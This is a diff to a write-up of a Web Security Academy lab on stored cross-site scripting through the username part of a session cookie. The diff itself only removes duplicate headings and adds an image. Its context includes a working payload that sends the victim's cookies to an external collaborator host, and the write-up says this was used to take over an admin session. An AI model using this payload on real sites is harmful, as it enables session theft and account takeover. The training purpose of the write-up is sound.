@@ -8,10 +8,6 @@
 
 ### **Summary**
 
-### **Summary**
-
-### **Summary**
-
 A stored cross-site scripting (XSS) vulnerability exists in the session cookie's username component on the `/my-account` page. The application uses a non-standard `username:token` structure inside the session cookie, and the username portion is reflected into the HTML response without sanitization. An attacker can inject arbitrary JavaScript into the username field, which is stored server-side and executed when any user (including an administrator) views the account page. This was leveraged to steal the admin's session cookie and delete a user account.
 
 ### **Affected Component**
@@ -49,6 +45,8 @@ A stored cross-site scripting (XSS) vulnerability exists in the session cookie's
 ```jsx
 GET /my-account?id=wiener HTTP/2Host: 0a7900eb039c391580202668002f00e1.web-security-academy.netCookie: session='"><svg/onload=fetch(`//krf15pnmii3dij1covlj30sw4naey3.oastify.com/${encodeURIComponent(document.cookie)}`)>%3a8PUp4kDxaB8tOyz4AF9cOO79xsGErSO2
 ```
+
+<img width="1535" height="862" alt="image" src="https://github.com/user-attachments/assets/baa5fb86-bdfa-43d7-89f6-fb37bc68a284" />
 
 **Collaborator interaction received (admin's cookie):**
 ```nix
